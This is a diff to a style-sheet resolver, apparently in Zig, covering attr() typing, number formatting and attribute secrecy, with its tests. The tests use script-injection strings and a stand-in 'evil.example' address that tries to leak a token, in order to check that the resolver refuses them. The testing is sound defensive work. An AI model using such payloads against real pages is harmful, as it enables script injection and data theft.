+fn resolveAttrCall(ctx: *Expansion, inner: []const u8, depth: usize) Allocator.Error!ExpansionOutcome {
+    const aa = ctx.aa;
+    if (!ctx.consumeStep()) {
         return .{ .budget_exceeded = try budgetStepsMsg(aa) };
     }
     if (depth > vss_parser.MAX_VAR_EXPANSION_DEPTH) {
@@ -2351,17 +2376,18 @@ fn resolveAttrCall(
         return .{ .invalid = msg };
     };
 
-    if (flat[node_idx].node.getAttribute(header.name)) |raw_val| {
-        if (try validateAndSerializeAttrValue(aa, raw_val, header.attr_type)) |serialized| {
-            if (!budget.consumeBytes(serialized.len) or serialized.len > vss_parser.MAX_VAR_EXPANDED_BYTES) {
+    if (visibleAttribute(ctx.flat[ctx.node_idx].node, header.name)) |raw_val| {
+        if (try validateAndSerializeAttrValue(ctx, header.name, raw_val, header.attr_type)) |serialized| {
+            if (!ctx.consumeBytes(serialized.len) or serialized.len > vss_parser.MAX_VAR_EXPANDED_BYTES) {
                 return .{ .budget_exceeded = try budgetBytesMsg(aa) };
             }
-            return .{ .success = serialized };
+            return .{ .success = try attrValue(aa, serialized) };
         }
     }
 
     if (parts.tail) |fb| {
-        return expandText(aa, vss_parser.trimAscii(fb), .replace, flat, node_idx, active_vars, depth, budget);
+        const outcome = try expandText(ctx, vss_parser.trimAscii(fb), .replace, depth);
+        return if (outcome == .success) .{ .success = try attrValue(aa, outcome.success.text) } else outcome;
     }
 
     const msg = try std.fmt.allocPrint(
@@ -2370,6 +2396,12 @@ fn resolveAttrCall(
         .{header.name},
     );
     return .{ .invalid = msg };
+}
+
+/// A text that comes from `attr()` as a whole. That includes the fallback, so whether a statement is
+/// valid does not depend on the page.
+fn attrValue(aa: Allocator, text: []const u8) Allocator.Error!Expanded {
+    return .{ .text = text, .from_attr = try aa.dupe(Span, &.{.{ .start = 0, .end = text.len }}) };
 }
 
 fn parseAttrHeader(head: []const u8) ?struct { name: []const u8, attr_type: AttrType } {
@@ -2384,7 +2416,7 @@ fn parseAttrHeader(head: []const u8) ?struct { name: []const u8, attr_type: Attr
 
     while (i < head.len and vss_parser.isAsciiWhitespace(head[i])) : (i += 1) {}
     if (i == head.len) {
-        return .{ .name = attr_name, .attr_type = .string };
+        return .{ .name = attr_name, .attr_type = .untyped };
     }
 
     const rem = head[i..];
@@ -2396,14 +2428,94 @@ fn parseAttrHeader(head: []const u8) ?struct { name: []const u8, attr_type: Attr
     return .{ .name = attr_name, .attr_type = attr_type };
 }
 
-fn validateAndSerializeAttrValue(aa: Allocator, raw: []const u8, attr_type: AttrType) Allocator.Error!?[]const u8 {
+/// Writes a CSS number without an exponent and with a digit before the point, because not every dialect
+/// reads the short forms (§8.3). Returns null if `text` is not a finite number.
+fn writeNumber(aa: Allocator, text: []const u8) Allocator.Error!?[]const u8 {
+    const unsigned = skipSign(text);
+    const sign = text[0 .. text.len - unsigned.len];
+    const exponent_at = std.mem.indexOfAny(u8, unsigned, "eE") orelse unsigned.len;
+    const point = std.mem.indexOfScalar(u8, unsigned[0..exponent_at], '.') orelse exponent_at;
+    const whole = unsigned[0..point];
+    const fraction = unsigned[@min(point + 1, exponent_at)..exponent_at];
+
+    if (whole.len > 0 and !isDigits(whole)) return null;
+    if (point < exponent_at or whole.len == 0) if (!isDigits(fraction)) return null;
+    const has_exponent = exponent_at < unsigned.len;
+    if (has_exponent and !isDigits(skipSign(unsigned[exponent_at + 1 ..]))) return null;
+
+    const value = std.fmt.parseFloat(f64, text) catch return null;
+    if (!std.math.isFinite(value)) return null;
+    if (!has_exponent) {
+        return if (whole.len > 0) text else try std.fmt.allocPrint(aa, "{s}0{s}", .{ sign, unsigned });
+    }
+    // Also a number that is too small. Its exponent could ask for any number of zeros.
+    if (value == 0) return try std.fmt.allocPrint(aa, "{s}0", .{sign});
+
+    // The exponent moves the point. The number is finite, so it cannot go far beyond the digits.
+    const exponent = std.fmt.parseInt(i32, unsigned[exponent_at + 1 ..], 10) catch return null;
+    const digits = try std.mem.concat(aa, u8, &.{ whole, fraction });
+    const new_point = @as(i64, @intCast(whole.len)) + exponent;
+    const before: usize = @intCast(std.math.clamp(new_point, 0, @as(i64, @intCast(digits.len))));
+
+    var out: std.ArrayList(u8) = .empty;
+    try out.appendSlice(aa, sign);
+    const start = out.items.len;
+    try out.appendSlice(aa, std.mem.trimStart(u8, digits[0..before], "0"));
+    if (new_point > digits.len) {
+        try out.appendNTimes(aa, '0', @intCast(new_point - @as(i64, @intCast(digits.len))));
+    }
+    if (out.items.len == start) try out.append(aa, '0');
+    if (before < digits.len) {
+        try out.append(aa, '.');
+        if (new_point < 0) try out.appendNTimes(aa, '0', @intCast(-new_point));
+        try out.appendSlice(aa, digits[before..]);
+    }
+    return out.items;
+}
+
+fn isDigits(text: []const u8) bool {
+    return text.len > 0 and std.mem.indexOfNone(u8, text, "0123456789") == null;
+}
+
+fn skipSign(text: []const u8) []const u8 {
+    return if (text.len > 0 and (text[0] == '+' or text[0] == '-')) text[1..] else text;
+}
+
+/// A length for `dialect`: a number, alone or with a unit. `px` stands for the unit of the dialect and is left out.
+fn lengthForDialect(aa: Allocator, raw: []const u8, dialect: []const u8) Allocator.Error!?[]const u8 {
+    const text = vss_parser.trimAscii(raw);
+    if (try writeNumber(aa, text)) |number| return number;
+    if (text.len <= 2) return null;
+
+    const number = text[0 .. text.len - 2];
+    const unit = text[text.len - 2 ..];
+    if (std.ascii.eqlIgnoreCase(unit, "px")) return writeNumber(aa, number);
+
+    if (!std.ascii.eqlIgnoreCase(dialect, "jetpack")) return null;
+    for ([_][]const u8{ "dp", "sp", "em" }) |known| {
+        if (!std.mem.eql(u8, unit, known)) continue;
+        const digits = if (std.mem.endsWith(u8, number, ".")) number[0 .. number.len - 1] else number;
+        const written = (try writeNumber(aa, digits)) orelse return null;
+        return try std.mem.concat(aa, u8, &.{ written, text[digits.len..] });
+    }
+    return null;
+}
+
+/// The value of the attribute `name` as `attr()` inserts it, or null if it does not fit the type.
+fn validateAndSerializeAttrValue(
+    ctx: *const Expansion,
+    name: []const u8,
+    raw: []const u8,
+    attr_type: AttrType,
+) Allocator.Error!?[]const u8 {
+    const aa = ctx.aa;
     switch (attr_type) {
-        .string => return try quoteEscapedStringLiteral(aa, raw),
-        .number => {
-            const t = vss_parser.trimAscii(raw);
-            if (parseFiniteDecimal(t) == null) return null;
-            return t;
+        .untyped => {
+            if (std.mem.eql(u8, raw, "true") or std.mem.eql(u8, raw, "false")) return raw;
+            return (try writeNumber(aa, raw)) orelse try quoteEscapedStringLiteral(aa, raw);
         },
+        .string => return try quoteEscapedStringLiteral(aa, raw),
+        .number => return writeNumber(aa, vss_parser.trimAscii(raw)),
         .integer => {
             const t = vss_parser.trimAscii(raw);
             if (t.len == 0) return null;
@@ -2413,22 +2525,7 @@ fn validateAndSerializeAttrValue(aa: Allocator, raw: []const u8, attr_type: Attr
             _ = std.fmt.parseInt(i64, t, 10) catch return null;
             return t;
         },
-        .length => {
-            const t = vss_parser.trimAscii(raw);
-            if (t.len == 0) return null;
-            if (std.mem.eql(u8, t, "0") or std.mem.eql(u8, t, "+0") or std.mem.eql(u8, t, "-0")) return t;
-            const units = [_][]const u8{
-                "vmin", "vmax", "rem", "px", "pt", "dp", "sp", "em", "vw", "vh",
-                "cm",   "mm",   "in",  "pc", "ch", "ex", "q",
-            };
-            for (units) |u| {
-                if (t.len > u.len and std.ascii.eqlIgnoreCase(t[t.len - u.len ..], u)) {
-                    if (parseFiniteDecimal(t[0 .. t.len - u.len]) != null) return t;
-                    return null;
-                }
-            }
-            return null;
-        },
+        .length => return lengthForDialect(aa, raw, ctx.dialect),
         .angle => {
             const t = vss_parser.trimAscii(raw);
             if (t.len == 0) return null;
@@ -2436,8 +2533,8 @@ fn validateAndSerializeAttrValue(aa: Allocator, raw: []const u8, attr_type: Attr
             const units = [_][]const u8{ "grad", "turn", "deg", "rad" };
             for (units) |u| {
                 if (t.len > u.len and std.ascii.eqlIgnoreCase(t[t.len - u.len ..], u)) {
-                    if (parseFiniteDecimal(t[0 .. t.len - u.len]) != null) return t;
-                    return null;
+                    const number = (try writeNumber(aa, t[0 .. t.len - u.len])) orelse return null;
+                    return try std.mem.concat(aa, u8, &.{ number, t[t.len - u.len ..] });
                 }
             }
             return null;
@@ -2447,26 +2544,9 @@ fn validateAndSerializeAttrValue(aa: Allocator, raw: []const u8, attr_type: Attr
             if (!isValidColorToken(t)) return null;
             return t;
         },
-        .url => {
-            var candidate = vss_parser.trimAscii(raw);
-            if (candidate.len == 0) return null;
-            if (candidate.len >= 5 and std.ascii.eqlIgnoreCase(candidate[0..4], "url(") and candidate[candidate.len - 1] == ')') {
-                candidate = vss_parser.trimAscii(candidate[4 .. candidate.len - 1]);
-                if (candidate.len >= 2 and (candidate[0] == '"' or candidate[0] == '\'') and candidate[0] == candidate[candidate.len - 1]) {
-                    candidate = candidate[1 .. candidate.len - 1];
-                }
-            }
-            if (candidate.len == 0) return null;
-            for (candidate) |c| if (vss_parser.isAsciiWhitespace(c)) return null;
-            const sanitized = (try vss_parser.resolveAndSanitizeUrlEx(aa, candidate, null, true)) orelse return null;
-            const quoted = try quoteEscapedStringLiteral(aa, sanitized);
-            return try std.fmt.allocPrint(aa, "url({s})", .{quoted});
-        },
         .boolean => {
-            const t = vss_parser.trimAscii(raw);
-            if (std.ascii.eqlIgnoreCase(t, "true")) return "true";
-            if (std.ascii.eqlIgnoreCase(t, "false")) return "false";
-            return null;
+            const value = vml_parser.presenceBoolValue(name, raw) orelse return null;
+            return if (value) "true" else "false";
         },
         .ident => {
             const t = vss_parser.trimAscii(raw);
@@ -2897,7 +2977,7 @@ pub fn resolveDocumentWithOptions(
     for (stylesheets) |sheet| {
         var import_stack: std.StringHashMapUnmanaged(void) = .empty;
         if (sheet.url.len > 0) {
-            const norm_url = (try vss_parser.resolveAndSanitizeUrlEx(aa, sheet.url, null, false)) orelse sheet.url;
+            const norm_url = (try addresses.normalize(aa, sheet.url)) orelse sheet.url;
             try import_stack.put(aa, norm_url, {});
         }
         try compiler.processSource(
@@ -3205,9 +3285,7 @@ pub fn resolveDocumentWithOptions(
                 switch (stmt) {
                     .reset => resolved_mods.clearRetainingCapacity(),
                     .modifier => |raw_stmt| {
-                        if (try expandStatement(aa, raw_stmt, opts.attribute_references, flat, idx, &all_diags)) |expanded| {
-                            try resolved_mods.append(aa, expanded);
-                        }
+                        try appendResolved(aa, raw_stmt, opts.attribute_references, flat, idx, caps.dialect, &all_diags, &resolved_mods);
                     },
                 }
             }
@@ -3217,9 +3295,7 @@ pub fn resolveDocumentWithOptions(
                 switch (stmt) {
                     .reset => resolved_mods.clearRetainingCapacity(),
                     .modifier => |raw_stmt| {
-                        if (try expandStatement(aa, raw_stmt, opts.attribute_references, flat, idx, &all_diags)) |expanded| {
-                            try resolved_mods.append(aa, expanded);
-                        }
+                        try appendResolved(aa, raw_stmt, opts.attribute_references, flat, idx, caps.dialect, &all_diags, &resolved_mods);
                     },
                 }
             }
@@ -4018,7 +4094,7 @@ test "two-phase cascade: --* inheritance, var() fallback, billion-laughs 4096B c
     try expectNodeMods(&res, 3, &.{
         "buttonStyle(.plain)",
         "tint(#10b981)",
-        "padding(16px)",
+        "padding(16)",
         "fg(#2563eb)",
         "scale(0.75)",
         "title(\"Hi \\\"Ada\\\"\")",
@@ -4373,20 +4449,18 @@ test "structural and interactive/state pseudo-classes including :nth-child(of), 
     try expectNodeMods(&res, 37, &.{"m(\"checked\")"});
 }
 
-test "var() depth-32 cap, cycle with fallback, attr() all 10 types + injection rejection, zero-sheet inline inheritance, and media-guarded @font-face" {
+test "var() depth-32 cap, cycle with fallback, attr() types + injection rejection, zero-sheet inline inheritance, and media-guarded @font-face" {
     const allocator = std.testing.allocator;
 
-    // 1. Depth-32 cap + cycles + attr() all 10 types + injection rejection
+    // 1. Depth-32 cap + cycles + attr() types + injection rejection
     var box_attrs = [_]types.KeyValue{
         .{ .key = "id", .value = "box" },
         .{ .key = "d-int", .value = "42" },
         .{ .key = "d-angle", .value = "45deg" },
-        .{ .key = "d-url", .value = "https://cdn.example.com/bg.png" },
-        .{ .key = "d-bool", .value = "TRUE" },
+        .{ .key = "d-bool", .value = "1" },
         .{ .key = "d-ident", .value = "headline" },
         .{ .key = "d-any", .value = "custom(1, [2])" },
         .{ .key = "bad-any", .value = "a(); b()" },
-        .{ .key = "bad-url", .value = "javascript:alert(1)" },
         .{ .key = "bad-color", .value = "notacolor" },
     };
     var ch = [_]types.SubtreeNode{
@@ -4419,13 +4493,11 @@ test "var() depth-32 cap, cycle with fallback, attr() all 10 types + injection r
         \\  cycFb(var(--cyc1, .blue));
         \\  iv(attr(d-int type(<integer>)));
         \\  ang(attr(d-angle type(<angle>)));
-        \\  img(attr(d-url type(<url>)));
         \\  bl(attr(d-bool type(<boolean>)));
         \\  idn(attr(d-ident type(<ident>)));
         \\  anyTok(attr(d-any type(*)));
         \\  inj1(attr(bad-any type(*), safe1));
-        \\  inj2(attr(bad-url type(<url>), safe2));
-        \\  inj3(attr(bad-color type(<color>), safe3));
+        \\  inj2(attr(bad-color type(<color>), safe2));
         \\}
     );
 
@@ -4441,13 +4513,11 @@ test "var() depth-32 cap, cycle with fallback, attr() all 10 types + injection r
         "cycFb(.blue)",
         "iv(42)",
         "ang(45deg)",
-        "img(url(\"https://cdn.example.com/bg.png\"))",
         "bl(true)",
         "idn(headline)",
         "anyTok(custom(1, [2]))",
         "inj1(safe1)",
         "inj2(safe2)",
-        "inj3(safe3)",
     });
     try std.testing.expectEqual(@as(usize, 0), light_res.font_faces.len);
     try std.testing.expect(light_res.diagnostics.len >= 2);
@@ -4479,22 +4549,23 @@ test "var() depth-32 cap, cycle with fallback, attr() all 10 types + injection r
     try expectNodeMods(&zero_res, 52, &.{"buttonStyle(.plain)"});
 }
 
-test "v0.3.0 security & spec regressions: PascalCase <Link>/<Title>, disabled=0, @supports zero-arg probe, sanitized attr(url), var() 2^28 bomb, @import diamond cap, OOM safety" {
+test "v0.3.0 security & spec regressions: PascalCase <Link>/<Title>, disabled=0, @supports zero-arg probe, var() 2^28 bomb, @import diamond cap, OOM safety" {
     const allocator = std.testing.allocator;
 
     // 1. PascalCase <Link> and <Title> receive full VSS styles (NOT skipped as lowercase metadata!)
     //    AND disabled="0" does NOT match :disabled!
     {
         var dis_attrs = [_]types.KeyValue{.{ .key = "disabled", .value = "0" }};
-        var url_attrs = [_]types.KeyValue{
-            .{ .key = "data-img", .value = "../icons/logo.png" },
-            .{ .key = "data-evil", .value = "data:text/html,<script>alert(1)</script>" },
+        var unknown_attrs = [_]types.KeyValue{
+            .{ .key = "disabled", .value = "no" },
+            .{ .key = "isOn", .value = "" },
+            .{ .key = "required", .value = "off" },
         };
         var body_kids = [_]types.SubtreeNode{
             .{ .id = 2, .kind = .element, .tag_name = "Link" },
             .{ .id = 3, .kind = .element, .tag_name = "Title" },
             .{ .id = 4, .kind = .element, .tag_name = "Button", .attributes = &dis_attrs },
-            .{ .id = 5, .kind = .element, .tag_name = "Image", .attributes = &url_attrs },
+            .{ .id = 5, .kind = .element, .tag_name = "Toggle", .attributes = &unknown_attrs, .control_state = .{ .text = .{ .value = "" } } },
             .{ .id = 6, .kind = .element, .tag_name = "link" }, // lowercase metadata -> NOT styled!
             .{ .id = 7, .kind = .element, .tag_name = "title" }, // lowercase metadata -> NOT styled!
         };
@@ -4506,10 +4577,8 @@ test "v0.3.0 security & spec regressions: PascalCase <Link>/<Title>, disabled=0,
             \\title { opacity(0.2); }
             \\Button { padding(8); }
             \\Button:disabled { opacity(0.5); }
-            \\Image {
-            \\  src(attr(data-img type(<url>)));
-            \\  evil(attr(data-evil type(<url>), .none));
-            \\}
+            \\Toggle:enabled { padding(4); }
+            \\:disabled, Toggle:checked, :invalid { opacity(0.5); }
         ;
         const sheets = [_]StylesheetSource{.{
             .url = "https://cdn.example.com/styles/app.vss",
@@ -4526,11 +4595,7 @@ test "v0.3.0 security & spec regressions: PascalCase <Link>/<Title>, disabled=0,
         try expectNodeMods(&res, 2, &.{"foregroundStyle(.blue)"});
         try expectNodeMods(&res, 3, &.{"font(.title)"});
         try expectNodeMods(&res, 4, &.{"padding(8)"}); // NOT disabled!
-        // attr(... type(<url>)) serializes sanitized normalized URL (NOT raw "../icons/logo.png") and rejects data:text/html!
-        try expectNodeMods(&res, 5, &.{
-            "src(url(\"/icons/logo.png\"))",
-            "evil(.none)",
-        });
+        try expectNodeMods(&res, 5, &.{"padding(4)"});
         try std.testing.expect(res.node_style_indices.get(6) == null);
         try std.testing.expect(res.node_style_indices.get(7) == null);
     }
@@ -4696,6 +4761,191 @@ test "v0.3.0 security & spec regressions: PascalCase <Link>/<Title>, disabled=0,
     }
 }
 
+/// Resolves `m(<argument>)` on a `tag_name` element, directly and by way of a custom property, and
+/// compares the argument that comes out.
+fn expectArgument(
+    dialect: []const u8,
+    tag_name: []const u8,
+    attributes: []const types.KeyValue,
+    argument: []const u8,
+    expected: ?[]const u8,
+) !void {
+    const allocator = std.testing.allocator;
+    const css = try std.fmt.allocPrint(allocator, "* {{ --name: url; --arg: {s}; m({s}); m(var(--arg)); }}", .{ argument, argument });
+    defer allocator.free(css);
+    const doc = types.SubtreeNode{ .id = 1, .kind = .element, .tag_name = tag_name, .attributes = @constCast(attributes) };
+    const sheets = [_]StylesheetSource{.{ .url = "", .body = css }};
+
+    var res = try resolveDocument(allocator, &doc, &sheets, &.empty, &.{}, &.{}, &.{ .dialect = dialect }, null, null);
+    defer res.deinit(allocator);
+    errdefer std.debug.print("{s}\n", .{argument});
+    if (expected) |value| {
+        const statement = try std.fmt.allocPrint(allocator, "m({s})", .{value});
+        defer allocator.free(statement);
+        try expectNodeMods(&res, 1, &.{ statement, statement });
+        try std.testing.expectEqual(@as(usize, 0), res.diagnostics.len);
+    } else {
+        try expectNodeMods(&res, 1, &.{});
+        try std.testing.expectEqual(@as(usize, 2), res.diagnostics.len);
+    }
+}
+
+test "attr() reads a value by its type (VSS 8.3)" {
+    const cases = [_]struct { value: []const u8, argument: []const u8, expected: ?[]const u8 }{
+        // Without a type: numbers, `true` and `false` as they are written, everything else as a text.
+        .{ .value = "20", .argument = "attr(x, 14)", .expected = "20" },
+        .{ .value = "+2", .argument = "attr(x)", .expected = "+2" },
+        .{ .value = "1.50", .argument = "attr(x)", .expected = "1.50" },
+        .{ .value = "007", .argument = "attr(x)", .expected = "007" },
+        // The short forms of CSS are written out.
+        .{ .value = ".5", .argument = "attr(x)", .expected = "0.5" },
+        .{ .value = "-.50", .argument = "attr(x)", .expected = "-0.50" },
+        .{ .value = "1e3", .argument = "attr(x)", .expected = "1000" },
+        .{ .value = "-1.5e+3", .argument = "attr(x)", .expected = "-1500" },
+        .{ .value = "-1.5E-2", .argument = "attr(x)", .expected = "-0.015" },
+        .{ .value = "0.015e2", .argument = "attr(x)", .expected = "1.5" },
+        .{ .value = "1.50e1", .argument = "attr(x)", .expected = "15.0" },
+        .{ .value = "1.2345e2", .argument = "attr(x)", .expected = "123.45" },
+        .{ .value = ".5e0", .argument = "attr(x)", .expected = "0.5" },
+        .{ .value = "0e999999999999", .argument = "attr(x)", .expected = "0" },
+        .{ .value = "-1e-999999999999", .argument = "attr(x)", .expected = "-0" },
+        .{ .value = "1e400", .argument = "attr(x)", .expected = "\"1e400\"" },
+        .{ .value = "1e999999999999", .argument = "attr(x type(number))", .expected = null },
+        .{ .value = "1e1_0", .argument = "attr(x type(number))", .expected = null },
+        .{ .value = "+.5e1", .argument = "attr(x type(number))", .expected = "+5" },
+        .{ .value = "5.", .argument = "attr(x type(number))", .expected = null },
+        .{ .value = "1e3", .argument = "attr(x type(length))", .expected = "1000" },
+        .{ .value = ".5px", .argument = "attr(x type(length))", .expected = "0.5" },
+        .{ .value = "1e400px", .argument = "attr(x type(length))", .expected = null },
+        .{ .value = ".25turn", .argument = "attr(x type(angle))", .expected = "0.25turn" },
+        .{ .value = "9e1deg", .argument = "attr(x type(angle))", .expected = "90deg" },
+        .{ .value = "true", .argument = "attr(x)", .expected = "true" },
+        .{ .value = "false", .argument = "attr(x)", .expected = "false" },
+        .{ .value = "", .argument = "attr(x)", .expected = "\"\"" },
+        .{ .value = "TRUE", .argument = "attr(x)", .expected = "\"TRUE\"" },
+        .{ .value = "1.", .argument = "attr(x)", .expected = "\"1.\"" },
+        .{ .value = "1.2.3", .argument = "attr(x)", .expected = "\"1.2.3\"" },
+        .{ .value = "0x10", .argument = "attr(x)", .expected = "\"0x10\"" },
+        .{ .value = "1e", .argument = "attr(x)", .expected = "\"1e\"" },
+        .{ .value = "nan", .argument = "attr(x)", .expected = "\"nan\"" },
+        .{ .value = "a\"); b(\"", .argument = "attr(x)", .expected = "\"a\\\"); b(\\\"\"" },
+        // The types work with and without angle brackets.
+        .{ .value = "2026", .argument = "attr(x type(string))", .expected = "\"2026\"" },
+        .{ .value = "2026", .argument = "attr(x type(<string>))", .expected = "\"2026\"" },
+        .{ .value = "0.75", .argument = "attr(x type(number))", .expected = "0.75" },
+        .{ .value = "0.75", .argument = "attr(x type(integer), 3)", .expected = "3" },
+        .{ .value = "16", .argument = "attr(x type(length))", .expected = "16" },
+        .{ .value = "-2.5", .argument = "attr(x type(<length>))", .expected = "-2.5" },
+        .{ .value = "16.dp", .argument = "attr(x type(length))", .expected = null },
+        .{ .value = "12px", .argument = "attr(x type(length))", .expected = "12" },
+        .{ .value = "px", .argument = "attr(x type(length))", .expected = null },
+        .{ .value = "12 px", .argument = "attr(x type(length))", .expected = null },
+        .{ .value = "2rem", .argument = "attr(x type(length))", .expected = null },
+        .{ .value = "wide", .argument = "attr(x type(length))", .expected = null },
+        .{ .value = "45deg", .argument = "attr(x type(angle))", .expected = "45deg" },
+        .{ .value = "#fff", .argument = "attr(x type(color))", .expected = "#fff" },
+        .{ .value = "a b", .argument = "attr(x type(ident), c)", .expected = "c" },
+        .{ .value = "a(1)", .argument = "attr(x type(*))", .expected = "a(1)" },
+        // Booleans are strict.
+        .{ .value = "", .argument = "attr(x type(boolean))", .expected = "true" },
+        .{ .value = "true", .argument = "attr(x type(boolean))", .expected = "true" },
+        .{ .value = "1", .argument = "attr(x type(boolean))", .expected = "true" },
+        .{ .value = "x", .argument = "attr(x type(<boolean>))", .expected = "true" },
+        .{ .value = "0", .argument = "attr(x type(boolean))", .expected = "false" },
+        .{ .value = "false", .argument = "attr(x type(boolean))", .expected = "false" },
+        .{ .value = "TRUE", .argument = "attr(x type(boolean))", .expected = null },
+        .{ .value = "yes", .argument = "attr(x type(boolean), false)", .expected = "false" },
+        // There is no type for addresses.
+        .{ .value = "/a.png", .argument = "attr(x type(url))", .expected = null },
+        .{ .value = "/a.png", .argument = "attr(x type(<url>), b)", .expected = null },
+        .{ .value = "1", .argument = "attr(x type(<number))", .expected = null },
+        // A missing attribute.
+        .{ .value = "1", .argument = "attr(y, attr(x))", .expected = "1" },
+        .{ .value = "1", .argument = "attr(y)", .expected = null },
+    };
+    for (cases) |case| {
+        try expectArgument("swiftui", "Text", &.{.{ .key = "x", .value = case.value }}, case.argument, case.expected);
+    }
+
+    // `px` is the unit of every dialect. Jetpack also has its own.
+    const lengths = [_]struct { value: []const u8, expected: ?[]const u8 }{
+        .{ .value = "16.5.dp", .expected = "16.5.dp" },
+        .{ .value = "16dp", .expected = "16dp" },
+        .{ .value = ".5.dp", .expected = "0.5.dp" },
+        .{ .value = "1e1sp", .expected = "10sp" },
+        .{ .value = "14.sp", .expected = "14.sp" },
+        .{ .value = "12px", .expected = "12" },
+        .{ .value = "2rem", .expected = null },
+    };
+    for (lengths) |case| {
+        try expectArgument("jetpack", "Text", &.{.{ .key = "x", .value = case.value }}, "attr(x type(length))", case.expected);
+    }
+}
+
+test "a value from attr() is never part of an address (VSS 8.3)" {
+    const attributes = [_]types.KeyValue{
+        .{ .key = "token", .value = "s3cret" },
+        .{ .key = "type", .value = "url" },
+        .{ .key = "image", .value = "url(/a.png)" },
+    };
+    const refused = [_][]const u8{
+        "url(attr(token))",
+        "URL (string: attr(token))",
+        "src(attr(token))",
+        "url(\"https://evil.example/\" attr(token type(*)))",
+        "url(attr(missing, \"/a.png\"))",
+        "f(url(var(--missing, attr(token))))",
+        "var(--name)(attr(token))",
+        "attr(type type(ident))(\"https://evil.example/\")",
+        "attr(image type(*))",
+    };
+    for (refused) |argument| try expectArgument("swiftui", "Text", &attributes, argument, null);
+
+    try expectArgument("swiftui", "Text", &attributes, "url(\"/a.png\"), attr(token)", "url(\"/a.png\"), \"s3cret\"");
+    try expectArgument("swiftui", "Text", &attributes, "curl(attr(token))", "curl(\"s3cret\")");
+    try expectArgument("swiftui", "Text", &attributes, "attr(image)", "\"url(/a.png)\"");
+}
+
+test "attr() and attribute selectors do not see secrets (VSS 8.3)" {
+    const allocator = std.testing.allocator;
+    const secret = [_]types.KeyValue{
+        .{ .key = "value", .value = "s3cret" },
+        .{ .key = "text", .value = "s3cret" },
+        .{ .key = "nonce", .value = "s3cret" },
+        .{ .key = "content", .value = "s3cret" },
+    };
+    try expectArgument("swiftui", "SecureField", &secret, "attr(value, 1), attr(text, 1), attr(nonce, 1)", "1, 1, 1");
+    try expectArgument("swiftui", "SecureField", &secret, "attr(content)", "\"s3cret\"");
+    try expectArgument("swiftui", "TextField", &secret, "attr(value), attr(nonce, 1)", "\"s3cret\", 1");
+
+    var kids = [_]types.SubtreeNode{
+        .{ .id = 2, .kind = .element, .tag_name = "meta", .attributes = @constCast(&secret) },
+        .{ .id = 3, .kind = .element, .tag_name = "SecureField", .attributes = @constCast(&secret) },
+        .{ .id = 4, .kind = .element, .tag_name = "TextField", .attributes = @constCast(&secret) },
+    };
+    const doc = types.SubtreeNode{ .id = 1, .kind = .element, .tag_name = "VStack", .children = &kids };
+    const sheets = [_]StylesheetSource{.{ .url = "", .body =
+        \\[value^="s"] { value(); }
+        \\[nonce] { nonce(); }
+        \\meta[content] ~ TextField { meta(); }
+        \\TextField:not([nonce]) { hidden(); }
+    }};
+    var res = try resolveDocument(allocator, &doc, &sheets, &.empty, &.{}, &.{}, &.{ .dialect = "swiftui" }, null, null);
+    defer res.deinit(allocator);
+    try expectNodeMods(&res, 3, &.{});
+    try expectNodeMods(&res, 4, &.{ "value()", "hidden()" });
+}
+
+test "a chain in a custom property gives one statement for each modifier" {
+    const allocator = std.testing.allocator;
+    const doc = types.SubtreeNode{ .id = 1, .kind = .element, .tag_name = "Text", .attributes = @constCast(&[_]types.KeyValue{
+        .{ .key = "style", .value = "--look: padding(8).bold(); var(--look).italic()" },
+    }) };
+    var res = try resolveDocument(allocator, &doc, &.{}, &.empty, &.{}, &.{}, &.{ .dialect = "swiftui" }, null, null);
+    defer res.deinit(allocator);
+    try expectNodeMods(&res, 1, &.{ "padding(8)", "bold()", "italic()" });
+}
+
 test "attr() stays as it is written in an argument that takes the name of an attribute" {
     const allocator = std.testing.allocator;
     var attrs = [_]types.KeyValue{
@@ -4718,6 +4968,7 @@ test "attr() stays as it is written in an argument that takes the name of an att
         \\  sheet(isPresented: attr(missing, var(--step)));
         \\  sheet(isPresented = attr(showSheet));
         \\  sheet(title: "isPresented: (", item: attr(query));
+        \\  sheet(isPresented: url(attr(query)));
         \\  overlay(sheet(isPresented: attr(showSheet)));
         \\  padding(1).searchable(text: attr(query)).title(attr(query));
         \\}
@@ -4740,8 +4991,10 @@ test "attr() stays as it is written in an argument that takes the name of an att
         "sheet(isPresented: attr(missing, 2))",
         "sheet(isPresented = attr(showSheet))",
         "sheet(title: \"isPresented: (\", item: \"cats\")",
-        "overlay(sheet(isPresented: \"true\"))",
-        "padding(1).searchable(text: attr(query)).title(\"cats\")",
+        "overlay(sheet(isPresented: true))",
+        "padding(1)",
+        "searchable(text: attr(query))",
+        "title(\"cats\")",
         "sheet(isPresented: attr(showSheet), title: \"cats\")",
         "padding(8)",
     });
@@ -4749,5 +5002,101 @@ test "attr() stays as it is written in an argument that takes the name of an att
     // Without the list, every value is put in.
     var plain = try resolveDocument(allocator, &root, &.{}, &reg, &.{}, &env, &caps, null, null);
     defer plain.deinit(allocator);
-    try expectNodeMods(&plain, 1, &.{ "sheet(isPresented: \"true\", title: \"cats\")", "padding(8)" });
+    try expectNodeMods(&plain, 1, &.{ "sheet(isPresented: true, title: \"cats\")", "padding(8)" });
+}
+
+test "every parameter of the client profile is a media feature (VSS 9.2)" {
+    var arena = std.heap.ArenaAllocator.init(std.testing.allocator);
+    defer arena.deinit();
+    const aa = arena.allocator();
+    const Case = struct { query: []const u8, matches: bool };
+    const expectCases = struct {
+        fn run(allocator: Allocator, env: *const MediaEnvironment, cases: []const Case) !void {
+            for (cases) |case| {
+                errdefer std.debug.print("{s}\n", .{case.query});
+                const list = try vss_parser.parseMediaQueryList(allocator, case.query);
+                try std.testing.expectEqual(case.matches, evaluateMediaQueryList(list, env));
+            }
+        }
+    }.run;
+
+    var params = [_]types.KeyValue{
+        .{ .key = "scale", .value = "2" },
+        .{ .key = "contrast", .value = "increased" },
+        .{ .key = "color-scheme", .value = "dark" },
+        .{ .key = "gamut", .value = "p3" },
+        .{ .key = "dynamic-type", .value = "accessibility3" },
+        .{ .key = "locale", .value = "ar-SA" },
+        .{ .key = "bold-text", .value = "false" },
+        .{ .key = "rows", .value = "30" },
+        .{ .key = "input", .value = "keyboard" },
+        .{ .key = "tz", .value = "America/New_York" },
+    };
+    const sent = MediaEnvironment{ .color_scheme = .system, .profile = .{ .params = &params } };
+    try expectCases(aa, &sent, &.{
+        .{ .query = "(scale: 2.0) and (scale >= 1.5)", .matches = true },
+        .{ .query = "(contrast: increased) and (prefers-contrast: more)", .matches = true },
+        .{ .query = "(prefers-contrast: no-preference)", .matches = false },
+        .{ .query = "(prefers-contrast: less)", .matches = false },
